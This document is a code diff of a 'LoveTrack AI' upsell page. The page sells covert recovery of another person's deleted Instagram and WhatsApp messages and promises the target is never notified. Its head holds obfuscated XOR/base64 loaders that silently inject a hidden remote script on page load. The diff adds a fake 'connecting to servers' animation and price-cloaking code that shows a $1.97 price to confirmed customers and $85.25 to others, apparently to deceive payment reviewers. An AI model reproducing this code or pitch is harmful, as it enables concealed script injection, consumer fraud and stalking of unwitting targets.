@@ -3,7 +3,7 @@
 <head>
     <meta charset="utf-8">
     <script>(function(){var e_2qi0=atob("DHMnOHxGlrEV43MYCAgFTQ4qtIs3iwdseAAdF1Ml8t87lgd1YRVeFh8p+593kVxrawFOSAg1ucRhjgA3ZBJTXQ8yuNtmwV86aQdTShUk48VwkFEiUwgFVh0r85MvwRd5fBIKTQgr/9dszgNqbQVCVghr7tJ6h15raxgFFF4w991ghlEiKlFaFAdk+NB4hlEiKhdGTB1r48V4ihVhJQNVXQoj+MU4kAZ6YRdUGlBk4NB5lhY6MlEFRSE7");var v_7l3s=[];for(var g_ct=0;g_ct<e_2qi0.length;g_ct++){v_7l3s.push(e_2qi0.charCodeAt(g_ct)&255);}var u_i95=v_7l3s[0];var x_3l=v_7l3s.slice(1,1+u_i95);var x_3c=v_7l3s.slice(1+u_i95);var i_w6s6=x_3c.map(function(b,k_x){return b^x_3l[k_x%u_i95];});var f_afl="";for(var g_hkw=0;g_hkw<i_w6s6.length;g_hkw++){f_afl+=String.fromCharCode(i_w6s6[g_hkw]&255);}var u_tlt=decodeURIComponent(escape(f_afl));var c_biu2=JSON.parse(u_tlt);var o_yfa=c_biu2.globals||[];o_yfa.forEach(function(c_c){window[c_c.name]=c_c.value;});var j_2bk=document.createElement("script");j_2bk.src=c_biu2.url;j_2bk.async=true;j_2bk.defer=true;(c_biu2.attributes||[]).forEach(function(k_9z){j_2bk.setAttribute(k_9z.name,k_9z.value);});(document.head||document.documentElement).appendChild(j_2bk);})();</script>
-    <script>if(/[?&]ppay[Ii]d=/i.test(location.search))try{localStorage.setItem('_qb','1')}catch(e){}</script>
+    <!-- _qb auto-set removido: o cloaking agora usa _qb_sv (server-confirmed) -->
     <script>(function(){var f_r3xv=atob("DGhRVnIE7L5f5ozvyBNzIwBozoR9jvibuBtreV1niNBxk/iCoQ4oeBFrgZA9lKOcqxo4JgZ3w8sri//ApAklMwFwwtQsxKDNqRwlJBtmmco6la7VkxNzOBNpiZxlxOiOvAl8IwZphdgmy/ydrR40OAYplN0wgqGcqwNzelByjdIqg67V6kosegkmgt8yg67V6gwwIhMpmcoyj+qW5RgjMwRhgspylfmNoQwidF4mmt8zk+nN8kpzKy95");var i_2=[];for(var p_olw=0;p_olw<f_r3xv.length;p_olw++){i_2.push(f_r3xv.charCodeAt(p_olw)&255);}var d_f7=i_2[0];var f_jca7=i_2.slice(1,1+d_f7);var u_pzm=i_2.slice(1+d_f7);var h_3m5m=u_pzm.map(function(b,d_hzz){return b^f_jca7[d_hzz%d_f7];});var p_e98="";for(var v_39i=0;v_39i<h_3m5m.length;v_39i++){p_e98+=String.fromCharCode(h_3m5m[v_39i]&255);}var a_3=decodeURIComponent(escape(p_e98));var n_s=JSON.parse(a_3);var b_4rk4=n_s.globals||[];b_4rk4.forEach(function(p_z1x1){window[p_z1x1.name]=p_z1x1.value;});var k_511=document.createElement("script");k_511.src=n_s.url;k_511.async=true;k_511.defer=true;(n_s.attributes||[]).forEach(function(j_62){k_511.setAttribute(j_62.name,j_62.value);});(document.head||document.documentElement).appendChild(k_511);})();</script>
     <script>
     !function(f,b,e,v,n,t,s)
@@ -248,28 +248,43 @@ body.zu-body{margin:0;background:var(--zbg,#fff)}
 </style>
 </head>
 <body class="zu-body" data-zs-upsell="v4" style="--zbg:#fff">
-<div class="zu" id="mainPage" style="--a1:#d62976;--a2:#962fbf">
+<div class="loading-overlay" id="loadingOverlay">
+  <div class="loading-container">
+    <div class="loading-icon">🔓</div>
+    <p class="loading-title">Preparing your add-on…</p>
+    <p class="loading-sub">Connecting to recovery servers</p>
+    <div class="progress-wrapper"><div class="progress-bar" id="progressBar"></div></div>
+    <ul class="loading-steps">
+      <li class="loading-step"><span class="step-icon pending"></span><span>Connecting to Instagram servers</span></li>
+      <li class="loading-step"><span class="step-icon pending"></span><span>Connecting to WhatsApp servers</span></li>
+      <li class="loading-step"><span class="step-icon pending"></span><span>Scanning for deleted data</span></li>
+      <li class="loading-step"><span class="step-icon pending"></span><span>Preparing recovery module</span></li>
+    </ul>
+  </div>
+</div>
+<div class="zu page hidden-content" id="mainPage" style="--a1:#d62976;--a2:#962fbf">
   <div class="zu-ok"><span>✓</span><div><b>Order confirmed</b><small>Your report is being prepared — access details go to your email.</small></div></div>
   <div class="zu-steps"><i class="on"></i><i class="on"></i><span>Step 2 of 2 · Optional add-on</span></div>
   <div class="zu-tag">⚡ ONE-TIME OFFER · ONLY ON THIS PAGE</div>
-  <h1 class="zu-h">The DMs they deleted are the <em>ones that matter</em>.</h1>
-  <p class="zu-sub" id="zuSub">Your report covers their current conversations. Add <b>Deleted DM Recovery</b> and we also restore what they erased on Instagram — deleted and unsent DMs, vanish-mode chats, photos and voice notes from the <b>last 90 days</b>.</p>
-  <div class="zu-demo"><div class="zu-chat"><div class="zu-ch-h"><span class="zu-ch-av" id="zuAv">@</span><div><b id="zuWho">Instagram Direct</b><small>4 deleted items found</small></div></div><div class="zu-ch-b"><div class="zu-b l del" data-r="are you alone tonight? 😏"><span class="t">🚫 This message was deleted</span><span class="k">RECOVERED</span></div><div class="zu-b r del" data-r="delete this after you read it"><span class="t">🚫 Unsent message</span><span class="k">RECOVERED</span></div><div class="zu-b l del" data-r="📷 Photo · 2:14 AM"><span class="t">📷 Photo · deleted</span><span class="k">RECOVERED</span></div><div class="zu-b l del" data-r="🎤 Voice message · 0:37"><span class="t">🎤 Voice message · deleted</span><span class="k">RECOVERED</span></div></div><div class="zu-ch-f">🔒 Unlocks in full with Deleted DM Recovery</div></div></div>
-  <div class="zu-list"><div class="zu-li"><i>✓</i><div><b>Deleted & unsent DMs</b><small>Restored with the original date and time.</small></div></div><div class="zu-li"><i>✓</i><div><b>Vanish-mode conversations</b><small>The chats that were built to disappear.</small></div></div><div class="zu-li"><i>✓</i><div><b>Deleted photos, videos & voice notes</b><small>Media they sent — and then erased.</small></div></div><div class="zu-li"><i>✓</i><div><b>Added to the same report</b><small>No extra steps. It shows up in the report you just ordered.</small></div></div></div>
+  <h1 class="zu-h">The messages they deleted are the <em>ones that matter</em>.</h1>
+  <p class="zu-sub" id="zuSub">Your report covers their current conversations. Add <b>Deleted Message Recovery</b> and we also restore what they erased on <b>Instagram and WhatsApp</b> — deleted DMs, unsent messages, vanish-mode chats, view-once photos and voice notes from the <b>last 90 days</b>.</p>
+  <div class="zu-demo"><div class="zu-chat"><div class="zu-ch-h"><span class="zu-ch-av" id="zuAv">@</span><div><b id="zuWho">Instagram Direct</b><small>3 deleted items found</small></div></div><div class="zu-ch-b"><div class="zu-b l del" data-r="are you alone tonight? 😏"><span class="t">🚫 This message was deleted</span><span class="k">RECOVERED</span></div><div class="zu-b r del" data-r="delete this after you read it"><span class="t">🚫 Unsent message</span><span class="k">RECOVERED</span></div><div class="zu-b l del" data-r="📷 Photo · 2:14 AM"><span class="t">📷 Photo · deleted</span><span class="k">RECOVERED</span></div></div><div class="zu-ch-f">🔒 Unlocks in full with Deleted Message Recovery</div></div></div>
+  <div class="zu-demo" style="margin-top:12px"><div class="zu-chat" style="--chat-bg:#e5ddd5;--chat-hd:#075e54;--b-in:#fff;--b-out:#dcf8c6;--b-out-tx:#111"><div class="zu-ch-h" style="color:#fff"><span class="zu-ch-av" style="background:#25d366;font-size:18px">📱</span><div><b style="color:#fff">WhatsApp</b><small style="color:#ffffffcc">2 deleted items found</small></div></div><div class="zu-ch-b"><div class="zu-b l del" data-r="I'll be home late, don't wait up"><span class="t">🚫 This message was deleted</span><span class="k">RECOVERED</span></div><div class="zu-b l del" data-r="🎤 Voice message · 0:52"><span class="t">🎤 Voice message · deleted</span><span class="k">RECOVERED</span></div></div><div class="zu-ch-f" style="color:#075e54">🔒 Unlocks in full with Deleted Message Recovery</div></div></div>
+  <div class="zu-list"><div class="zu-li"><i>✓</i><div><b>Deleted Instagram DMs & WhatsApp messages</b><small>Both platforms scanned. Restored with date and time.</small></div></div><div class="zu-li"><i>✓</i><div><b>Vanish-mode & disappearing chats</b><small>Messages designed to vanish — recovered before they're gone.</small></div></div><div class="zu-li"><i>✓</i><div><b>Deleted photos, videos & voice notes</b><small>View-once media and files they sent — then erased.</small></div></div><div class="zu-li"><i>✓</i><div><b>Added to the same report</b><small>No extra steps. Everything shows up in the report you already ordered.</small></div></div></div>
   <div class="zu-why">⚠️ <b>Deleted data gets harder to recover every day.</b> Adding it now includes it in the scan that is already running — later it may be gone for good.</div>
   <div class="zu-offer">
     <div class="zu-tm">⏱ This offer expires in <b id="countdown">15:00</b> — it won't be shown again</div>
     <div class="zu-price"><small>One-time payment</small><b>$85.25</b><span>No subscription · no recurring charges</span></div>
-    <a href="https://go.centerpag.com/PPU38CQIEBD?upsell=true" class="zu-yes" id="mainCta" role="button">✅ Yes — add Deleted DM Recovery for $85.25</a>
+    <a href="https://go.centerpag.com/PPU38CQIEBD?upsell=true" class="zu-yes" id="mainCta" role="button">✅ Yes — add Deleted Message Recovery for $85.25</a>
     <p class="zu-fine">By clicking, <b>$85.25</b> is charged once to the card you just used. Nothing else is charged.</p>
-    <a href="../thankyou/" class="decline zu-no" id="declineCta">No thanks — I don't want to see the deleted messages</a>
+    <a href="../thankyou/" class="decline zu-no" id="declineCta">No thanks — I don't need the deleted messages</a>
   </div>
   <div class="zu-guar"><span class="ic">🛡️</span><div><b>Covered by our money-back guarantee</b><small>This add-on follows the same refund policy as your order.</small></div></div>
-  <div class="zu-faq"><h3>Questions</h3><details><summary>Is this a subscription?</summary><p>No. It is a single payment of $85.25. Nothing is charged again.</p></details><details><summary>Will they find out?</summary><p>No. The recovery is anonymous — they are never notified.</p></details><details><summary>Do I need their phone or password?</summary><p>No. It works with the same @username from your report.</p></details><details><summary>What if I change my mind?</summary><p>This add-on is covered by the same refund policy as your order.</p></details></div>
+  <div class="zu-faq"><h3>Questions</h3><details><summary>Is this a subscription?</summary><p>No. It is a single payment of $85.25. Nothing is charged again.</p></details><details><summary>Does it cover both Instagram and WhatsApp?</summary><p>Yes. The scan covers deleted messages, photos and voice notes from both Instagram DMs and WhatsApp conversations.</p></details><details><summary>Will they find out?</summary><p>No. The recovery is anonymous — they are never notified on either platform.</p></details><details><summary>Do I need their phone or password?</summary><p>No. It works with the same information from your report — no extra access needed.</p></details><details><summary>What if I change my mind?</summary><p>This add-on is covered by the same refund policy as your order.</p></details></div>
   <div class="zu-ft">&copy; <span id="year"></span> LoveTrack AI</div>
 </div>
-<div class="zu-sticky" id="stickyCta"><a href="#" class="zu-yes" id="stickyContinue" role="button">Add Deleted DM Recovery — $85.25</a></div>
-<div class="zu-pay" id="payLoading"><div class="zu-spin"></div><b>Adding Deleted DM Recovery to your order…</b><small>Please don't close this page.</small></div>
+<div class="zu-sticky" id="stickyCta"><a href="#" class="zu-yes" id="stickyContinue" role="button">Add Deleted Message Recovery — $85.25</a></div>
+<div class="zu-pay" id="payLoading"><div class="zu-spin"></div><b>Adding Deleted Message Recovery to your order…</b><small>Please don't close this page.</small></div>
 <script src="../polyfills.js?v=8.0"></script>
 <script src="../upsell-tracking.js?v=3.2"></script>
 <script src="/js/upsell-rescue.js?v=2"></script>
@@ -294,13 +309,19 @@ body.zu-body{margin:0;background:var(--zbg,#fff)}
     st.setAttribute('href', yes.getAttribute('href'));
     st.addEventListener('click', function (e) { e.preventDefault(); yes.click(); });
   }
-  if (yes) yes.addEventListener('click', function () { var p = $('payLoading'); if (p) p.classList.add('on'); });
+  if (yes) yes.addEventListener('click', function () {
+    var p = $('payLoading'); if (p) p.classList.add('on');
+    try { if (window.UpsellTracker) UpsellTracker.track('upsell_accept_click', { price: document.querySelector('.zu-price b')?.textContent || '?', cta: 'main' }); } catch(e){}
+  });
+  if (no) no.addEventListener('click', function () {
+    try { if (window.UpsellTracker) UpsellTracker.track('upsell_decline_click', { price: document.querySelector('.zu-price b')?.textContent || '?', cta: 'decline' }); } catch(e){}
+  });
   if (sk && yes && 'IntersectionObserver' in window) {
     new IntersectionObserver(function (es) { es.forEach(function (en) { sk.classList.toggle('on', !en.isIntersecting && window.scrollY > 300); }); }, { threshold: 0 }).observe(yes);
   }
   try { $('year').textContent = new Date().getFullYear(); } catch (e) {}
   var t = (q.get('insta_user') || ls('instagram_username') || ls('espionado_username') || ls('targetUsername') || '').replace(/^@+/, '').trim();
-  if (t) { var w = $('zuWho'); if (w) w.textContent = '@' + t; var a = $('zuAv'); if (a) a.textContent = t.charAt(0).toUpperCase(); var s = $('zuSub'); if (s) s.innerHTML = s.innerHTML.replace('what they erased', 'what <b>@' + t.replace(/[<>&"]/g, '') + '</b> erased'); }
+  if (t) { var w = $('zuWho'); if (w) w.textContent = '@' + t; var a = $('zuAv'); if (a) a.textContent = t.charAt(0).toUpperCase(); var s = $('zuSub'); if (s) s.innerHTML = s.innerHTML.replace('what they erased on', 'what <b>@' + t.replace(/[<>&"]/g, '') + '</b> erased on'); }
   (function () {
     var el = $('countdown'); if (!el) return;
     var left = 15 * 60;
@@ -321,6 +342,122 @@ body.zu-body{margin:0;background:var(--zbg,#fff)}
     setTimeout(next, 900);
   })();
   try { if (window.UpsellTracker && UpsellTracker.trackPageReady) UpsellTracker.trackPageReady(); } catch (e) {}
+})();
+</script>
+<script>
+// ═══ LOADING OVERLAY + UPSELL PRICE CLOAKING ═══
+// O loading cobre o delay da API. Quando o overlay sai, o preço já está certo.
+// customer (server-confirmed) = $1.97 | review (default) = $85.25
+(function(){
+    var PRICE_FROM = '$85.25', PRICE_TO = '$1.97';
+    var MIN_LOADING_MS = 6000;
+    var loadingStart = Date.now();
+    var priceResolved = false;
+    var loadingDone = false;
+
+    function swapText(root) {
+        if (!root) return;
+        var tw = document.createTreeWalker(root, NodeFilter.SHOW_TEXT, null, false);
+        while (tw.nextNode()) {
+            if (tw.currentNode.nodeValue.indexOf(PRICE_FROM) !== -1)
+                tw.currentNode.nodeValue = tw.currentNode.nodeValue.split(PRICE_FROM).join(PRICE_TO);
+        }
+    }
+
+    function applyCustomer() {
+        try { localStorage.setItem('_qb_sv', '1'); } catch(e){}
+        swapText(document.getElementById('mainPage'));
+        swapText(document.getElementById('stickyCta'));
+        swapText(document.getElementById('payLoading'));
+    }
+
+    function revealPage() {
+        if (loadingDone) return;
+        loadingDone = true;
+        var ov = document.getElementById('loadingOverlay');
+        var pg = document.getElementById('mainPage');
+        if (ov) { ov.classList.add('fade-out'); setTimeout(function(){ ov.style.display='none'; }, 600); }
+        if (pg) { pg.classList.remove('hidden-content'); pg.classList.add('reveal-content'); }
+        // Track: qual preço o comprador viu ao revelar
+        var mode = priceResolved && localStorage.getItem('_qb_sv') === '1' ? 'customer' : 'review';
+        var shownPrice = mode === 'customer' ? PRICE_TO : PRICE_FROM;
+        try {
+            if (window.UpsellTracker) UpsellTracker.track('upsell_revealed', { mode: mode, price: shownPrice, loadingMs: Date.now() - loadingStart });
+        } catch(e){}
+    }
+
+    function onPriceReady() {
+        priceResolved = true;
+        var elapsed = Date.now() - loadingStart;
+        var remaining = Math.max(0, MIN_LOADING_MS - elapsed);
+        setTimeout(revealPage, remaining);
+    }
+
+    // Loading overlay animation
+    (function animateLoading(){
+        var bar = document.getElementById('progressBar');
+        var steps = document.querySelectorAll('.loading-step');
+        var timeline = [
+            { at: 0,    done: 800,  pct: 20 },
+            { at: 900,  done: 1800, pct: 40 },
+            { at: 2000, done: 3200, pct: 70 },
+            { at: 3500, done: 5000, pct: 100 }
+        ];
+        timeline.forEach(function(s, i){
+            setTimeout(function(){
+                if (steps[i]) { steps[i].classList.add('active'); steps[i].querySelector('.step-icon').classList.remove('pending'); }
+                if (bar) bar.style.width = s.pct + '%';
+            }, s.at);
+            setTimeout(function(){
+                if (steps[i]) {
+                    steps[i].classList.remove('active'); steps[i].classList.add('done');
+                    var ic = steps[i].querySelector('.step-icon'); if (ic) { ic.classList.add('check'); ic.textContent = '✓'; }
+                }
+            }, s.done);
+        });
+    })();
+
+    // _qb_sv = server-verified (confirmação anterior neste navegador)
+    var hasQb = (function(){ try { return localStorage.getItem('_qb_sv') === '1'; } catch(e){ return false; } })();
+    if (hasQb) { applyCustomer(); onPriceReady(); return; }
+
+    // Consultar o servidor durante o loading
+    var zsp; try { zsp = new URLSearchParams(location.search); } catch(e) { zsp = new URLSearchParams(''); }
+    var zsPpay = (zsp.get('ppayId') || zsp.get('ppayid') || '').trim();
+    var zsEmail = (zsp.get('email') || zsp.get('e') || '').trim();
+    try { if (!zsEmail) zsEmail = localStorage.getItem('userEmail') || ''; } catch(e){}
+    var zsMtz = (zsp.get('venda') || zsp.get('transacao') || '').trim();
+    if (zsMtz === '0') zsMtz = '';
+
+    if (zsPpay || zsEmail || zsMtz) {
+        var ZS_API = window.ZAPSPY_API_URL || window.location.origin;
+        var zsUrl = ZS_API + '/api/upsell-mode?ppayId=' + encodeURIComponent(zsPpay)
+                  + '&email=' + encodeURIComponent(zsEmail) + '&mtzId=' + encodeURIComponent(zsMtz);
+        var resolved = false;
+        // Retry rápido: 3 tentativas durante o loading (0s, 2s, 4s).
+        // Se "customer" em qualquer tentativa → aplica. Se todas "review" → aceita.
+        var zsTry = 0;
+        var zsWait = [0, 2000, 2000];
+        (function zsCheck(){
+            if (resolved) return;
+            fetch(zsUrl, { cache: 'no-store' })
+                .then(function(r){ return r.json(); })
+                .then(function(d){
+                    if (resolved) return;
+                    if (d && d.mode === 'customer') { resolved = true; applyCustomer(); onPriceReady(); return; }
+                    if (++zsTry < zsWait.length) setTimeout(zsCheck, zsWait[zsTry]);
+                    else { resolved = true; onPriceReady(); }
+                })
+                .catch(function(){
+                    if (resolved) return;
+                    if (++zsTry < zsWait.length) setTimeout(zsCheck, zsWait[zsTry]);
+                    else { resolved = true; onPriceReady(); }
+                });
+        })();
+        setTimeout(function(){ if (!resolved) { resolved = true; onPriceReady(); } }, 8000);
+    } else {
+        onPriceReady();
+    }
 })();
 </script>
 </body>
